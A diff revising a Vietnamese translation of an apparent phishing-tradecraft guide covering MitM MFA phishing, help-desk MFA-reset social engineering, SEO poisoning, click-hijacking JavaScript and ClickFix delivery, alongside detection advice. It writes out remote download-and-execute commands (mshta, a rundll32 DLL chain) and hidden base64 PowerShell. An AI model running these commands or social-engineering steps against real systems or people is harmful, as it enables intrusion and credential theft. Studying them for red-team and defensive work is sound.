-![Người dùng & Nhóm - Chiến dịch: Lưu ý rằng Hồ sơ gửi cho phép gửi email thử nghiệm để xem email Phishing cuối cùng sẽ trông như thế nào](<../../images/image (192).png>)
+![Người dùng & Nhóm - Chiến dịch: Lưu ý rằng Hồ sơ gửi cho phép gửi email thử nghiệm để xem email lừa đảo cuối cùng sẽ trông như thế nào](<../../images/image (192).png>)
 
-Khi mọi thứ đã sẵn sàng, hãy khởi chạy chiến dịch!
+Khi mọi thứ đã sẵn sàng, chỉ cần khởi chạy chiến dịch!
 
-## Sao chép trang web
+## <span class="translation-source-anchor" id="website-cloning"></span>Sao chép trang web
 
-Nếu vì lý do nào đó bạn muốn sao chép trang web, hãy xem trang sau:
+Nếu vì bất kỳ lý do nào bạn muốn sao chép trang web, hãy xem trang sau:
 
 
 {{#ref}}
 clone-a-website.md
 {{#endref}}
 
-## Tài liệu & Tệp cài backdoor
+## <span class="translation-source-anchor" id="backdoored-documents--files"></span>Tài liệu & Tệp cài cửa hậu
 
-Trong một số đợt đánh giá Phishing (chủ yếu là với Red Team), bạn cũng sẽ muốn **gửi các tệp có chứa một dạng backdoor nào đó** (có thể là C2 hoặc chỉ là thứ gì đó kích hoạt xác thực).\
-Xem trang sau để biết một số ví dụ:
+Trong một số đợt đánh giá lừa đảo (chủ yếu dành cho Đội Đỏ), bạn cũng sẽ muốn **gửi các tệp có chứa một dạng cửa hậu nào đó** (có thể là C2 hoặc chỉ là thứ gì đó kích hoạt xác thực).\
+Hãy xem trang sau để biết một số ví dụ:
 
 
 {{#ref}}
 phishing-documents.md
 {{#endref}}
 
-## Phishing MFA
+## <span class="translation-source-anchor" id="phishing-mfa"></span>Lừa đảo MFA
 
-### Qua Proxy MitM
+### <span class="translation-source-anchor" id="via-proxy-mitm"></span>Qua proxy MitM
 
-Cuộc tấn công trước khá tinh vi vì bạn giả mạo một trang web thật và thu thập thông tin người dùng nhập vào. Đáng tiếc, nếu người dùng nhập sai mật khẩu hoặc ứng dụng bạn giả mạo được cấu hình với 2FA, **thông tin này sẽ không giúp bạn mạo danh người dùng bị lừa**.
+Cuộc tấn công trước đó khá tinh vi vì bạn giả mạo một trang web thật và thu thập thông tin do người dùng nhập vào. Đáng tiếc là nếu người dùng nhập sai mật khẩu hoặc ứng dụng bạn giả mạo được cấu hình xác thực hai yếu tố, **thông tin này sẽ không giúp bạn mạo danh người dùng bị lừa**.
 
-Đây là lúc các công cụ như [**evilginx2**](https://github.com/kgretzky/evilginx2)**,** [**CredSniper**](https://github.com/ustayready/CredSniper) và [**muraena**](https://github.com/muraenateam/muraena) phát huy tác dụng. Công cụ này cho phép bạn thực hiện một cuộc tấn công kiểu MitM. Về cơ bản, cuộc tấn công diễn ra như sau:
+Đây là lúc các công cụ như [**evilginx2**](https://github.com/kgretzky/evilginx2)**,** [**CredSniper**](https://github.com/ustayready/CredSniper) và [**muraena**](https://github.com/muraenateam/muraena) trở nên hữu ích. Công cụ này cho phép bạn tạo một cuộc tấn công kiểu MitM. Về cơ bản, cuộc tấn công diễn ra như sau:
 
 1. Bạn **giả mạo biểu mẫu đăng nhập** của trang web thật.
-2. Người dùng **gửi** **thông tin đăng nhập** đến trang giả mạo của bạn, rồi công cụ gửi chúng đến trang web thật, **kiểm tra xem thông tin đăng nhập có hợp lệ không**.
-3. Nếu tài khoản được cấu hình với **2FA**, trang MitM sẽ yêu cầu mã này và khi **người dùng nhập** mã, công cụ sẽ gửi mã đến trang web thật.
-4. Khi người dùng đã xác thực, bạn (với tư cách kẻ tấn công) sẽ **thu thập được thông tin đăng nhập, 2FA, cookie và mọi thông tin** từ các tương tác của người dùng trong lúc công cụ đang thực hiện MitM.
+2. Người dùng **gửi** **thông tin xác thực** của họ đến trang giả mạo của bạn, rồi công cụ gửi thông tin đó đến trang web thật, **kiểm tra xem thông tin xác thực có hợp lệ hay không**.
+3. Nếu tài khoản được cấu hình **2FA**, trang MitM sẽ yêu cầu mã đó; khi **người dùng nhập** mã, công cụ sẽ gửi mã đến trang web thật.
+4. Sau khi người dùng xác thực thành công, bạn (với tư cách kẻ tấn công) sẽ **thu thập được thông tin xác thực, mã 2FA, cookie và mọi thông tin** từ tất cả các tương tác trong khi công cụ đang thực hiện MitM.
 
-### Qua VNC
+### <span class="translation-source-anchor" id="via-vnc"></span>Qua VNC
 
-Nếu thay vì **đưa nạn nhân đến một trang độc hại** có giao diện giống trang gốc, bạn đưa họ đến một **phiên VNC có trình duyệt kết nối với trang web thật** thì sao? Bạn sẽ có thể xem họ làm gì, đánh cắp mật khẩu, MFA được sử dụng, cookie...\
-Bạn có thể làm việc này bằng [**EvilnVNC**](https://github.com/JoelGMSec/EvilnoVNC).<sup>[[3]](#references)[[4]](#references)</sup>
+Nếu thay vì **đưa nạn nhân đến một trang độc hại** có giao diện giống trang gốc, bạn đưa họ vào một **phiên VNC với trình duyệt kết nối đến trang web thật** thì sao? Bạn sẽ có thể theo dõi những gì họ làm, đánh cắp mật khẩu, mã MFA được sử dụng, cookie...\
+Bạn có thể làm điều này bằng [**EvilnVNC**](https://github.com/JoelGMSec/EvilnoVNC).<sup>[[3]](#references)[[4]](#references)</sup>
 
-## Phát hiện việc bị phát hiện
+## <span class="translation-source-anchor" id="detecting-the-detection"></span>Phát hiện việc bị phát hiện
 
-Rõ ràng, một trong những cách tốt nhất để biết bạn đã bị phát hiện hay chưa là **tìm tên miền của bạn trong các blacklist**. Nếu tên miền xuất hiện trong danh sách, có nghĩa là nó đã bị phát hiện là đáng ngờ theo cách nào đó.\
-Một cách đơn giản để kiểm tra xem tên miền của bạn có xuất hiện trong blacklist nào không là dùng [https://malwareworld.com/](https://malwareworld.com)
+Rõ ràng, một trong những cách tốt nhất để biết liệu bạn có bị phát hiện hay chưa là **tìm kiếm tên miền của bạn trong các danh sách đen**. Nếu tên miền xuất hiện trong danh sách, thì bằng cách nào đó tên miền của bạn đã bị đánh dấu là đáng ngờ.\
+Một cách dễ dàng để kiểm tra xem tên miền của bạn có xuất hiện trong danh sách đen nào không là sử dụng [https://malwareworld.com/](https://malwareworld.com)
 
-Tuy nhiên, còn có những cách khác để biết nạn nhân có **chủ động tìm kiếm hoạt động Phishing đáng ngờ ngoài thực tế hay không**, như được giải thích tại:
+Tuy nhiên, còn có những cách khác để biết liệu nạn nhân có đang **chủ động tìm kiếm hoạt động lừa đảo đáng ngờ ngoài thực tế** như được giải thích trong:
 
 
 {{#ref}}
 detecting-phising.md
 {{#endref}}
 
-Bạn có thể **mua một tên miền có tên rất giống với tên miền của nạn nhân** và/hoặc **tạo chứng chỉ** cho một **tên miền phụ** thuộc tên miền do bạn kiểm soát, **có chứa** **từ khóa** trong tên miền của nạn nhân. Nếu **nạn nhân** thực hiện bất kỳ **tương tác DNS hoặc HTTP** nào với chúng, bạn sẽ biết rằng họ **đang chủ động tìm kiếm** các tên miền đáng ngờ và bạn cần hoạt động thật kín đáo.<sup>[[2]](#references)</sup>
+Bạn có thể **mua một tên miền có tên rất giống** với tên miền của nạn nhân **và/hoặc tạo chứng chỉ** cho một **tên miền phụ** thuộc tên miền do bạn kiểm soát, **có chứa** **từ khóa** trong tên miền của nạn nhân. Nếu **nạn nhân** thực hiện bất kỳ **tương tác DNS hoặc HTTP** nào với chúng, bạn sẽ biết rằng **họ đang chủ động tìm kiếm** các tên miền đáng ngờ và bạn cần phải thật kín đáo.<sup>[[2]](#references)</sup>
 
-### Đánh giá email Phishing
+### <span class="translation-source-anchor" id="evaluate-the-phishing"></span>Đánh giá email lừa đảo
 
-Dùng [**Phishious** ](https://github.com/Rices/Phishious)để đánh giá xem email của bạn sẽ vào thư mục spam, bị chặn hay gửi thành công.
+Dùng [**Phishious** ](https://github.com/Rices/Phishious)để đánh giá xem email của bạn sẽ vào thư mục thư rác, bị chặn hay gửi thành công.
 
-## Chiếm đoạt danh tính bằng tương tác trực tiếp (Đặt lại MFA qua bộ phận hỗ trợ)
+## <span class="translation-source-anchor" id="high-touch-identity-compromise-help-desk-mfa-reset"></span>Xâm phạm danh tính cần tương tác trực tiếp (đặt lại MFA qua bộ phận hỗ trợ)
 
-Các nhóm xâm nhập hiện đại ngày càng bỏ qua hoàn toàn các mồi nhử qua email và **nhắm trực tiếp vào quy trình hỗ trợ dịch vụ/khôi phục danh tính** để vượt qua MFA. Cuộc tấn công hoàn toàn theo kiểu "living-off-the-land": khi đã có thông tin đăng nhập hợp lệ, kẻ điều hành sẽ di chuyển ngang bằng các công cụ quản trị tích hợp sẵn – không cần malware.<sup>[[6]](#references)</sup>
+Các nhóm xâm nhập hiện đại ngày càng bỏ qua hoàn toàn các chiêu dụ qua email và **nhắm trực tiếp vào quy trình hỗ trợ dịch vụ/khôi phục danh tính** để vô hiệu hóa MFA.  Cuộc tấn công hoàn toàn theo kiểu “tận dụng công cụ sẵn có”: khi đã chiếm được thông tin đăng nhập hợp lệ, kẻ vận hành sẽ di chuyển ngang bằng các công cụ quản trị tích hợp sẵn – không cần phần mềm độc hại.<sup>[[6]](#references)</sup>
 
-### Quy trình tấn công
-1. Thu thập thông tin về nạn nhân
-   * Thu thập thông tin cá nhân và công việc từ LinkedIn, các vụ rò rỉ dữ liệu, GitHub công khai, v.v.
-   * Xác định các danh tính có giá trị cao (lãnh đạo, IT, tài chính) và tìm hiểu **chính xác quy trình hỗ trợ** để đặt lại mật khẩu/MFA.
-2. Social engineering theo thời gian thực
-   * Gọi điện, liên hệ qua Teams hoặc chat với bộ phận hỗ trợ, giả mạo mục tiêu (thường dùng **caller-ID giả mạo** hoặc **giọng nói nhân bản**).
-   * Cung cấp PII đã thu thập trước đó để vượt qua bước xác minh dựa trên kiến thức.
-   * Thuyết phục nhân viên **đặt lại secret MFA** hoặc thực hiện **SIM-swap** cho số điện thoại đã đăng ký.
-3. Các hành động ngay sau khi có quyền truy cập (≤60 phút trong các trường hợp thực tế)
-   * Thiết lập chỗ đứng thông qua bất kỳ cổng web SSO nào.
-   * Liệt kê AD / AzureAD bằng các công cụ có sẵn (không thả binary):
+### <span class="translation-source-anchor" id="attack-flow"></span>Luồng tấn công
+1. Thu thập thông tin về nạn nhân 
+   * Thu thập thông tin cá nhân và thông tin doanh nghiệp từ LinkedIn, các vụ rò rỉ dữ liệu, GitHub công khai, v.v.  
+   * Xác định các danh tính có giá trị cao (lãnh đạo, nhân viên CNTT, tài chính) và tìm hiểu **quy trình chính xác của bộ phận hỗ trợ** để đặt lại mật khẩu/MFA.
+2. Tấn công kỹ nghệ xã hội theo thời gian thực  
+   * Gọi điện, liên hệ qua Teams hoặc trò chuyện với bộ phận hỗ trợ, giả danh mục tiêu (thường bằng **giả mạo ID người gọi** hoặc **giọng nói nhân bản**).  
+   * Cung cấp thông tin nhận dạng cá nhân (PII) đã thu thập trước đó để vượt qua bước xác minh dựa trên kiến thức.  
+   * Thuyết phục nhân viên hỗ trợ **đặt lại bí mật MFA** hoặc thực hiện **hoán đổi SIM** trên số di động đã đăng ký.
+3. Các hành động ngay sau khi có quyền truy cập (≤60 phút trong các trường hợp thực tế)  
+   * Thiết lập chỗ đứng ban đầu thông qua bất kỳ cổng SSO web nào.  
+   * Liệt kê AD/AzureAD bằng các công cụ tích hợp sẵn (không thả tệp nhị phân):
      ```powershell
      # list directory groups & privileged roles
      Get-ADGroup -Filter * -Properties Members | ?{$_.Members -match $env:USERNAME}
@@ -488,43 +488,43 @@ Các nhóm xâm nhập hiện đại ngày càng bỏ qua hoàn toàn các mồi
      # Enumerate devices the account can login to
      Get-MgUserRegisteredDevice -UserId <user@corp.local>
      ```
-   * Di chuyển ngang bằng **WMI**, **PsExec** hoặc các agent **RMM** hợp pháp đã được đưa vào danh sách cho phép trong môi trường.
+   * Di chuyển ngang bằng **WMI**, **PsExec** hoặc các tác nhân **RMM** hợp pháp đã được đưa vào danh sách cho phép trong môi trường.
 
-### Phát hiện & Giảm thiểu
-* Xem việc khôi phục danh tính qua bộ phận hỗ trợ là **thao tác đặc quyền** – yêu cầu xác thực tăng cường và phê duyệt của quản lý.
-* Triển khai các quy tắc **Identity Threat Detection & Response (ITDR)** / **UEBA** để cảnh báo khi:  
-  * Phương thức MFA bị thay đổi + xác thực từ thiết bị / vị trí địa lý mới.  
-  * Cùng một principal được nâng quyền ngay lập tức (user-→-admin).  
-* Ghi âm các cuộc gọi tới bộ phận hỗ trợ và yêu cầu **gọi lại số điện thoại đã đăng ký trước đó** trước khi đặt lại.
-* Triển khai **Just-In-Time (JIT) / Privileged Access** để các tài khoản vừa được đặt lại **không tự động thừa hưởng token có đặc quyền cao**.
+### <span class="translation-source-anchor" id="detection--mitigation"></span>Phát hiện và giảm thiểu
+* Hãy xem việc khôi phục danh tính qua bộ phận hỗ trợ là một **thao tác đặc quyền** – yêu cầu xác thực tăng cường và phê duyệt của quản lý.
+* Triển khai các quy tắc **Phát hiện và ứng phó mối đe dọa danh tính (ITDR)** / **UEBA** để cảnh báo về:  
+  * Phương thức MFA thay đổi + xác thực từ thiết bị / vị trí địa lý mới.  
+  * Cùng một tài khoản được nâng quyền ngay lập tức (người dùng → quản trị viên).  
+* Ghi âm các cuộc gọi đến bộ phận hỗ trợ và yêu cầu **gọi lại số điện thoại đã đăng ký** trước khi thực hiện bất kỳ thao tác đặt lại nào.
+* Triển khai **quyền truy cập đúng lúc (JIT) / quyền truy cập đặc quyền** để các tài khoản vừa được đặt lại **không** tự động kế thừa mã thông báo có đặc quyền cao.
 
 ---
 
-## Đánh lạc hướng quy mô lớn – SEO Poisoning & chiến dịch “ClickFix”
-Các nhóm tội phạm phổ thông bù đắp chi phí cho các chiến dịch nhắm mục tiêu kỹ lưỡng bằng các cuộc tấn công đại trà, biến **công cụ tìm kiếm và mạng quảng cáo thành kênh phát tán**.<sup>[[6]](#references)</sup>
+## <span class="translation-source-anchor" id="at-scale-deception--seo-poisoning--clickfix-campaigns"></span>Đánh lừa trên quy mô lớn – đầu độc SEO và chiến dịch “ClickFix”
+Các nhóm tội phạm phổ thông bù đắp chi phí cho hoạt động tấn công nhắm mục tiêu cao bằng các cuộc tấn công hàng loạt, biến **công cụ tìm kiếm và mạng quảng cáo thành kênh phát tán**.<sup>[[6]](#references)</sup>
 
-1. **SEO poisoning / malvertising** đẩy một kết quả giả mạo như `chromium-update[.]site` lên đầu quảng cáo tìm kiếm.
-2. Nạn nhân tải xuống một **first-stage loader** nhỏ (thường là JS/HTA/ISO). Ví dụ được Unit 42 ghi nhận:
+1. **Đầu độc SEO / quảng cáo độc hại** đẩy một kết quả giả mạo như `chromium-update[.]site` lên đầu quảng cáo tìm kiếm.
+2. Nạn nhân tải xuống một **trình tải giai đoạn đầu** nhỏ (thường là JS/HTA/ISO). Ví dụ được Unit 42 phát hiện:
    * `RedLine stealer`
    * `Lumma stealer`
    * `Lampion Trojan`
-3. Loader đánh cắp cookie trình duyệt + cơ sở dữ liệu thông tin xác thực, sau đó tải xuống một **loader chạy ngầm**, quyết định – *theo thời gian thực* – có triển khai:
+3. Trình tải đánh cắp cookie trình duyệt và cơ sở dữ liệu thông tin xác thực, sau đó tải về một **trình tải ngầm** để quyết định – *theo thời gian thực* – có triển khai:
    * RAT (ví dụ: AsyncRAT, RustDesk)
-   * ransomware / wiper
-   * thành phần duy trì hiện diện (khóa Run trong registry + scheduled task)
+   * mã độc tống tiền / mã độc xóa dữ liệu
+   * thành phần duy trì sự hiện diện (khóa Run trong registry + tác vụ đã lên lịch)
 
-### Mẹo tăng cường bảo mật
-* Chặn các domain mới đăng ký và áp dụng **Advanced DNS / URL Filtering** cho cả *quảng cáo tìm kiếm* lẫn email.
-* Chỉ cho phép cài đặt phần mềm từ các gói MSI đã ký / Store, dùng chính sách để chặn thực thi `HTA`, `ISO`, `VBS`.
+### <span class="translation-source-anchor" id="hardening-tips"></span>Mẹo tăng cường bảo mật
+* Chặn các miền mới đăng ký và thực thi **lọc DNS / URL nâng cao** trên cả *quảng cáo tìm kiếm* lẫn email.
+* Giới hạn cài đặt phần mềm ở các gói MSI có chữ ký / từ Store; dùng chính sách để cấm thực thi `HTA`, `ISO`, `VBS`.
 * Giám sát các tiến trình con của trình duyệt khi mở trình cài đặt:
   ```yaml
   - parent_image: /Program Files/Google/Chrome/*
     and child_image: *\\*.exe
   ```
-* Tìm các LOLBins thường bị first-stage loader lạm dụng (ví dụ: `regsvr32`, `curl`, `mshta`).
+* Tìm kiếm các LOLBin thường bị trình tải giai đoạn đầu lạm dụng (ví dụ: `regsvr32`, `curl`, `mshta`).
 
-### Chiếm quyền click nút tải xuống bằng cách chuyển hướng qua TDS
-Một số cổng phần mềm giả mạo vẫn để `href` tải xuống hiển thị trỏ đến URL GitHub/release **thật**, nhưng chiếm quyền tương tác đầu tiên của người dùng bằng JavaScript và đưa nạn nhân vào chuỗi **Traffic Distribution System (TDS)**.<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="download-button-click-hijacking-with-tds-handoff"></span>Chiếm quyền nhấp vào nút tải xuống bằng cách chuyển tiếp qua TDS
+Một số cổng phần mềm giả mạo giữ cho thuộc tính tải xuống hiển thị `href` trỏ đến URL GitHub/bản phát hành **thật** , nhưng chiếm quyền tương tác **đầu tiên** của người dùng bằng JavaScript và thay vào đó đưa nạn nhân vào một chuỗi **Hệ thống phân phối lưu lượng (TDS)** .<sup>[[9]](#references)</sup>
 
 ```javascript
 const cachedOpen = window.open;
@@ -536,87 +536,87 @@ document.addEventListener(isChromeDesktop() ? "mousedown" : "click", (e) => {
 }, true);
 ```
 
-Các đặc điểm chính:
-- Hook thường chạy ở **capture phase** (`true`) trên `document`, nên được kích hoạt trước các handler của trang web.
-- Chrome thường dùng `mousedown` thay vì `click` để giữ redirect gắn với một **user gesture** hợp lệ và tăng khả năng bypass popup-blocker.
-- Một số biến thể mở sẵn `about:blank` hoặc kích hoạt click trên `<a target="_blank">` được tạo tự động, rồi chỉ sau đó mới gán URL TDS.
-- Giới hạn ở phía trình duyệt thường được lưu trong `localStorage`, nên **lần click đầu tiên** có thể dẫn đến malware, trong khi các lần refresh/thử lại sẽ chuyển về link hiển thị trông có vẻ vô hại.
-- TDS có thể lọc theo referrer, domain truy cập, GEO, fingerprint trình duyệt/thiết bị, kiểm tra VPN/datacenter, ngữ cảnh click và bộ đếm theo phiên, khiến việc analyst phát lại không cho kết quả nhất quán.
+Đặc điểm chính:
+- Hook thường chạy trong **giai đoạn capture** (`true`) trên `document`, nên nó kích hoạt trước các trình xử lý của trang web.
+- Chrome thường dùng `mousedown` thay vì `click` để gắn chuyển hướng với một **thao tác hợp lệ của người dùng** và tăng khả năng vượt qua trình chặn cửa sổ bật lên.
+- Một số biến thể mở sẵn `about:blank` hoặc tạo các cú nhấp chuột `<a target="_blank">` giả lập, rồi chỉ sau đó mới gán URL TDS.
+- Các giới hạn phía trình duyệt thường được lưu trong `localStorage`, vì vậy **lần nhấp đầu tiên** có thể dẫn đến mã độc, còn các lần làm mới/thử lại sẽ quay về liên kết hiển thị trông có vẻ vô hại.
+- TDS có thể lọc theo referrer, miền truy cập, GEO, dấu vân tay trình duyệt/thiết bị, kiểm tra VPN/trung tâm dữ liệu, ngữ cảnh nhấp chuột và bộ đếm theo phiên, khiến việc phát lại của nhà phân tích không thể dự đoán.
 
-Ý tưởng cho defender:
-- So sánh `href` **được hiển thị** với đích điều hướng **thực tế** được tạo ra khi click.
-- Tìm các handler `document.addEventListener(..., true)` gọi cả `preventDefault()` và `stopImmediatePropagation()` cùng với `window.open`, `about:blank` hoặc click anchor được tạo tự động.
-- Xem các cụm domain tải phần mềm mới đăng ký cùng tải một stage CloudFront/JS là dấu hiệu có giá trị cao của mô hình SEO-poisoning/TDS.
+Ý tưởng cho bên phòng thủ:
+- So sánh `href` được **hiển thị** với đích điều hướng **thực tế** được tạo ra khi nhấp.
+- Tìm các trình xử lý `document.addEventListener(..., true)` gọi cả `preventDefault()` lẫn `stopImmediatePropagation()` quanh `window.open`, `about:blank` hoặc các cú nhấp vào thẻ neo được giả lập.
+- Coi các cụm miền tải phần mềm mới đăng ký cùng tải một giai đoạn CloudFront/JS là dấu hiệu có độ tin cậy cao của mô hình đầu độc SEO/TDS.
 
-### ClickFix từ các trang xác minh giả mạo + các lượt tải LOLBAS trông như tải archive
-Một số nhánh TDS dẫn đến trang xác minh giả mạo (kiểu Cloudflare/IUAM), hướng dẫn nạn nhân chạy một Windows binary đáng tin cậy như sau:<sup>[[9]](#references)</sup>
+### <span class="translation-source-anchor" id="clickfix-from-fake-verification-pages--archive-looking-lolbas-fetches"></span>ClickFix từ các trang xác minh giả mạo + các lệnh gọi LOLBAS trông như tải tệp lưu trữ
+Một số nhánh TDS kết thúc ở trang xác minh giả mạo (kiểu Cloudflare/IUAM), yêu cầu nạn nhân chạy một tệp nhị phân Windows đáng tin cậy, chẳng hạn như:<sup>[[9]](#references)</sup>
 
 ```cmd
 C:\Windows\SysWOW64\mshta.exe https://example[.]com/navy.7z
 ```
 
-Ghi chú:
-- `mshta.exe` thực thi **HTA/VBScript ở đầu phản hồi**, ngay cả khi URL giả dạng một archive `.7z`; dữ liệu archive được nối thêm có thể chỉ là mồi nhử.
-- Các stage tiếp theo thường tiếp tục giả dạng loại file (`.rtf` cho PowerShell, `.asar` cho Python, ZIP chứa binary được đệm thêm dữ liệu), rồi chuyển sang **manual PE mapping / in-memory execution**.
-- Nếu bạn đang ứng phó với một chuỗi tấn công như vậy, hãy lưu lại **network + memory từ lần chạy thành công đầu tiên**: những lần phát lại sau có thể chỉ cho thấy một đường dẫn installer/SFX lành tính hoặc thất bại vì payload/key release được ràng buộc với TDS session ban đầu.
+Notes:
+- `mshta.exe` thực thi **HTA/VBScript ở đầu phản hồi**, ngay cả khi URL giả dạng một tệp lưu trữ `.7z`; dữ liệu lưu trữ được nối thêm có thể chỉ là mồi nhử.
+- Các giai đoạn tiếp theo thường tiếp tục đánh lừa về loại tệp (`.rtf` cho PowerShell, `.asar` cho Python, tệp ZIP chứa nhị phân được đệm thêm dữ liệu), rồi chuyển sang **ánh xạ PE thủ công / thực thi trong bộ nhớ**.
+- Nếu bạn đang ứng phó với một trong các chuỗi này, hãy bảo toàn **dữ liệu mạng + bộ nhớ từ lần chạy thành công đầu tiên**: các lần phát lại sau đó có thể chỉ cho thấy một đường dẫn trình cài đặt/SFX vô hại hoặc thất bại vì việc phát hành tải trọng/khóa đã được ràng buộc với phiên TDS ban đầu.
 
-### Thủ pháp phát tán DLL kiểu ClickFix (giả mạo bản cập nhật CERT)
-* Mồi nhử: trang tư vấn CERT quốc gia được sao chép, có nút **Update** hiển thị hướng dẫn “khắc phục” từng bước. Nạn nhân được hướng dẫn chạy một batch để tải DLL xuống rồi thực thi bằng `rundll32`.<sup>[[12]](#references)</sup>
-* Chuỗi batch thường gặp:
+### <span class="translation-source-anchor" id="clickfix-dll-delivery-tradecraft-fake-cert-update"></span>Kỹ thuật phát tán DLL qua ClickFix (bản cập nhật CERT giả mạo)
+* Mồi nhử: bản sao thông báo tư vấn của CERT quốc gia có nút **Cập nhật** hiển thị hướng dẫn “khắc phục” từng bước. Nạn nhân được chỉ dẫn chạy một tệp batch tải DLL xuống rồi thực thi bằng `rundll32`.<sup>[[12]](#references)</sup>
+* Chuỗi batch thường gặp được ghi nhận:
   ```cmd
   echo powershell -Command "Invoke-WebRequest -Uri 'https://example[.]org/notepad2.dll' -OutFile '%TEMP%\notepad2.dll'"
   echo timeout /t 10
   echo rundll32.exe "%TEMP%\notepad2.dll",notepad
   ```
-  * `Invoke-WebRequest` ghi payload vào `%TEMP%`, một khoảng chờ ngắn giúp che giấu độ trễ mạng, sau đó `rundll32` gọi entrypoint được export (`notepad`).
-* DLL beacon thông tin nhận dạng host và thăm dò C2 vài phút một lần. Các lệnh từ xa được gửi dưới dạng **PowerShell mã hóa base64**, thực thi ẩn và bypass policy:
+  * `Invoke-WebRequest` ghi tải trọng vào `%TEMP%`, một khoảng chờ ngắn che giấu độ trễ mạng, sau đó `rundll32` gọi điểm vào được xuất (`notepad`).
+* DLL gửi thông tin nhận dạng máy chủ và thăm dò C2 vài phút một lần. Các lệnh từ xa được gửi dưới dạng **PowerShell mã hóa base64** , thực thi ẩn và bỏ qua chính sách:
   ```powershell
   powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "[System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('<b64_task>')) | Invoke-Expression"
   ```
-  * Điều này duy trì tính linh hoạt của C2 (server có thể thay đổi task mà không cần cập nhật DLL) và ẩn cửa sổ console. Tìm các tiến trình PowerShell con của `rundll32.exe` có cả `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression`.
-* Defenders có thể tìm các callback HTTP(S) theo dạng `...page.php?tynor=<COMPUTER>sss<USER>` và chu kỳ polling 5 phút sau khi DLL được load.
+  * Cách này duy trì tính linh hoạt của C2 (máy chủ có thể thay đổi tác vụ mà không cần cập nhật DLL) và ẩn các cửa sổ dòng lệnh. Hãy tìm các tiến trình PowerShell con của `rundll32.exe` cùng sử dụng `-WindowStyle Hidden` + `FromBase64String` + `Invoke-Expression`.
+* Bên phòng thủ có thể tìm các lệnh gọi lại HTTP(S) theo mẫu `...page.php?tynor=<COMPUTER>sss<USER>` và chu kỳ thăm dò 5 phút sau khi DLL được tải.
 
 ---
 
-## Malvertising kích hoạt khi hiển thị thông qua RTB
+## <span class="translation-source-anchor" id="display-triggered-malvertising-through-rtb"></span>Phát tán quảng cáo độc hại qua RTB được kích hoạt khi hiển thị
 
-Không giống kết quả tìm kiếm được tài trợ cần có lượt click, quảng cáo RTB có thể load JavaScript của bên thứ ba khi creative được hiển thị trên website hoặc app. Citizen Lab quan sát thấy các ad tag gọi đến một decision server riêng biệt kèm theo advertising identifier. Hầu hết impression nhận được phản hồi trống; một số impression được chọn có thể nhận JavaScript. Vì vậy, phản hồi lành tính khi phát lại không chứng minh rằng mọi người xem đều nhận được cùng một nội dung.<sup>[[14]](#references)</sup>
+Khác với kết quả tìm kiếm được tài trợ cần người dùng nhấp vào, quảng cáo RTB có thể tải JavaScript của bên thứ ba khi nội dung quảng cáo được hiển thị trên trang web hoặc ứng dụng. Citizen Lab ghi nhận các thẻ quảng cáo gọi một máy chủ quyết định riêng biệt cùng với các mã định danh quảng cáo. Hầu hết lượt hiển thị quảng cáo nhận được phản hồi trống; một số lượt được chọn có thể nhận JavaScript. Vì vậy, phản hồi lành tính khi phát lại không chứng minh rằng mọi người xem đều nhận được cùng một nội dung.<sup>[[14]](#references)</sup>
 
-Đây là một **cơ chế phân phối**, bản thân nó không phải exploit: thực thi JavaScript trong ngữ cảnh hiển thị quảng cáo không tự động cài đặt spyware. Exploit bên dưới của browser hoặc OS không được tiết lộ, vì vậy chỉ riêng một impression quảng cáo hoặc request đến decision server không phải bằng chứng đã bị nhiễm. Để tìm hiểu về khía cạnh liên kết identifier của việc nhắm mục tiêu RTB, xem [Threat Modeling and Identity Separation](../../privacy/threat-modeling-and-identity-separation.md).<sup>[[14]](#references)</sup>
+Đây là một **cơ chế phân phối**, chứ bản thân nó không phải là một vụ khai thác: việc thực thi JavaScript trong ngữ cảnh hiển thị quảng cáo không tự động cài đặt phần mềm gián điệp. Không có thông tin tiết lộ về lỗ hổng khai thác của trình duyệt hoặc hệ điều hành, vì vậy chỉ riêng một lượt hiển thị quảng cáo hoặc yêu cầu gửi đến máy chủ quyết định không phải là bằng chứng đã bị lây nhiễm. Để biết về khía cạnh liên kết định danh trong nhắm mục tiêu RTB, xem [Mô hình hóa mối đe dọa và tách biệt danh tính](../../privacy/threat-modeling-and-identity-separation.md).<sup>[[14]](#references)</sup>
 
-## Các chiến dịch Phishing được tăng cường bằng AI
-Attackers hiện kết hợp **API LLM và voice-clone** để tạo các mồi nhử được cá nhân hóa hoàn toàn và tương tác theo thời gian thực.
+## <span class="translation-source-anchor" id="ai-enhanced-phishing-operations"></span>Chiến dịch lừa đảo qua mạng được tăng cường bằng AI
+Kẻ tấn công hiện kết hợp **LLM và API nhân bản giọng nói** để tạo mồi nhử được cá nhân hóa hoàn toàn và tương tác theo thời gian thực.
 
-| Layer | Ví dụ về cách threat actor sử dụng |
+| Lớp | Ví dụ về cách tác nhân đe dọa sử dụng |
 |-------|-----------------------------|
-|Automation|Tạo và gửi hơn 100 nghìn email / SMS với cách diễn đạt được ngẫu nhiên hóa và tracking link.|
-|Generative AI|Tạo email *một lần*, đề cập đến các thương vụ M&A công khai, câu đùa nội bộ trên social media; giả giọng CEO bằng deepfake trong các vụ lừa đảo qua cuộc gọi lại.|
-|Agentic AI|Tự động đăng ký domain, thu thập open-source intel, soạn email cho giai đoạn tiếp theo khi nạn nhân click nhưng không gửi thông tin đăng nhập.|
+|Tự động hóa|Tạo và gửi hơn 100 nghìn email/SMS với câu chữ được ngẫu nhiên hóa và liên kết theo dõi.|
+|AI tạo sinh|Tạo email *dành riêng cho từng người* , đề cập đến các thương vụ M&A công khai, những câu đùa nội bộ trên mạng xã hội; giả giọng CEO bằng deepfake trong trò lừa đảo gọi lại.|
+|AI tác nhân|Tự động đăng ký tên miền, thu thập thông tin tình báo nguồn mở, soạn email ở giai đoạn tiếp theo khi nạn nhân nhấp vào nhưng không gửi thông tin đăng nhập.|
 
-**Biện pháp phòng vệ:**  
-• Thêm **dynamic banner** để làm nổi bật các tin nhắn được gửi từ automation không đáng tin cậy (thông qua bất thường ARC/DKIM).  
-• Triển khai **cụm từ thử thách sinh trắc học giọng nói** cho các yêu cầu qua điện thoại có rủi ro cao.  
-• Liên tục mô phỏng các mồi nhử do AI tạo ra trong chương trình nâng cao nhận thức – template tĩnh đã lỗi thời.
+**Biện pháp phòng thủ:**  
